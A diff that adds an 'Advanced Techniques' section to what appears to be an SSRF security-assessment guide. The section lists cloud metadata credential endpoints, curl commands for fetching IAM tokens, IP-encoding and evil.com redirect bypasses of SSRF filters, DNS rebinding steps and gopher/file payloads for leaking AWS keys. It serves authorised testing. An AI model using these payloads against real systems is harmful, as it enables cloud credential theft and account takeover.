@@ -110,7 +110,138 @@ Flag any test skipped because it could expose secrets or reach an unapproved des
 Record the request count and any request blocked before egress.
 Keep metadata artifacts restricted to the assessment team.
 
+## Advanced Techniques
+
+### Cloud metadata endpoint reference
+
+#### AWS (IMDSv1)
+
+```
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE_NAME
+http://169.254.169.254/latest/user-data
+http://169.254.169.254/latest/meta-data/identity-credentials/ec2/security-credentials/ec2-instance
+http://169.254.169.254/latest/dynamic/instance-identity/document
+```
+
+#### AWS (IMDSv2 — requires token)
+
+```bash
+TOKEN=$(curl -X PUT "http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 21600")
+curl -H "X-aws-ec2-metadata-token: $TOKEN" http://169.254.169.254/latest/meta-data/iam/security-credentials/
+```
+
+#### GCP
+
+```
+http://metadata.google.internal/computeMetadata/v1/
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+http://metadata.google.internal/computeMetadata/v1/project/project-id
+http://metadata.google.internal/computeMetadata/v1/instance/attributes/kube-env
+```
+Required header: `Metadata-Flavor: Google`
+
+#### Azure
+
+```
+http://169.254.169.254/metadata/instance?api-version=2021-02-01
+http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/
+http://169.254.169.254/metadata/instance/compute?api-version=2021-02-01
+```
+Required header: `Metadata: true`
+
+#### DigitalOcean
+
+```
+http://169.254.169.254/metadata/v1/
+http://169.254.169.254/metadata/v1/id
+http://169.254.169.254/metadata/v1/user-data
+```
+
+#### Alibaba Cloud
+
+```
+http://100.100.100.200/latest/meta-data/
+http://100.100.100.200/latest/meta-data/ram/security-credentials/ROLE_NAME
+```
+
+#### Oracle Cloud
+
+```
+http://169.254.169.254/opc/v1/instance/
+http://169.254.169.254/opc/v2/instance/ (requires Authorization: Bearer Oracle)
+```
+
+#### AWS ECS Task Metadata
+
+```
+http://169.254.170.2/v2/credentials/GUID  (from AWS_CONTAINER_CREDENTIALS_RELATIVE_URI env var)
+```
+
+### IP address bypass patterns
+
+When the SSRF filter blocks `169.254.169.254`, try alternative representations:
+
+| Representation | Value | Bypasses |
+|---|---|---|
+| Decimal | `http://2852039166/` | String-match filters |
+| Hex | `http://0xA9FEA9FE/` | Regex filters |
+| Octal | `http://0251.0376.0251.0376/` | Dotted decimal checks |
+| Mixed octal | `http://0251.254.169.0xFE/` | Strict format checks |
+| IPv6 mapped | `http://[::ffff:169.254.169.254]/` | IPv4-only filters |
+| IPv6 shorthand | `http://[::ffff:a9fe:a9fe]/` | IPv4-only filters |
+| IPv6 AWS | `http://[fd00:ec2::254]/` | IPv4 blocklist (AWS only) |
+| Decimal with overflow | `http://425.510.425.510/` | Weak parsers (rare) |
+| URL encoding | `http://169.254.169.254%00@evil.com/` | Host parser confusion |
+| DNS rebinding | Controlled domain resolving to 169.254.169.254 | DNS-based filters |
+| Redirect | `http://evil.com/redirect?url=http://169.254.169.254/` | URL-only filters |
+| Short URL | `http://tinyurl.com/XXXX` → 169.254.169.254 | Domain allowlist |
+
+### IMDSv2 bypass techniques
+
+IMDSv2 requires a PUT request to get a token, which many SSRF vectors can't send. Bypass strategies:
+
+1. **Find SSRF that allows PUT method**: Some URL fetchers support arbitrary methods via parameter (`?method=PUT`).
+2. **Redirect from PUT-capable endpoint**: Chain an internal endpoint that makes PUT requests to the metadata service.
+3. **Container breakout**: ECS task metadata at `http://169.254.170.2/` does not require IMDSv2 tokens.
+4. **Hop limit bypass**: IMDSv2 sets `X-aws-ec2-metadata-token-ttl-seconds` with hop limit 1 — if the SSRF runs on the same instance, the hop limit is not a barrier.
+5. **Environment variable leak**: `AWS_CONTAINER_CREDENTIALS_RELATIVE_URI` contains the ECS credential path.
+
+### DNS rebinding attack
+
+```
+1. Victim fetcher resolves attacker.com → legitimate IP (passes allowlist check)
+2. TTL expires, attacker.com now resolves → 169.254.169.254
+3. Fetcher follows redirect or makes second request to 169.254.169.254
+```
+
+Requires: DNS server with low TTL, SSRF that makes two requests or follows redirects after re-resolution.
+
+### Protocol smuggling via SSRF
+
+| Protocol | Payload | Target |
+|---|---|---|
+| Gopher | `gopher://169.254.169.254:80/_GET%20/latest/meta-data/%20HTTP/1.1%0AHost:%20169.254.169.254%0A%0A` | AWS IMDSv1 |
+| File | `file:///proc/self/environ` | Leak env vars with AWS keys |
+| Dict | `dict://169.254.169.254:80/` | Port probe |
+
+### Severity assessment
+
+| Finding | Severity | Condition |
+|---|---|---|
+| IAM credentials retrieved via SSRF | Critical | Full cloud account compromise potential |
+| Metadata instance identity leaked | High | Region, account ID, instance role exposed |
+| User-data contains secrets | Critical | Hardcoded credentials in launch scripts |
+| IMDSv1 reachable (no IMDSv2 enforcement) | High | No token required for credential access |
+| Blind SSRF to metadata (no response) | Medium | Confirmed reach but no data exfiltration |
+| GCP service account token retrieved | Critical | Lateral movement in GCP project |
+| Azure managed identity token retrieved | Critical | Azure resource access |
+| DNS rebinding to metadata confirmed | High | Bypasses IP-based SSRF filters |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
+- HackTricks — Cloud SSRF: https://book.hacktricks.wiki/en/pentesting-web/ssrf-server-side-request-forgery/cloud-ssrf.html
+- PayloadsAllTheThings — SSRF: https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Request%20Forgery
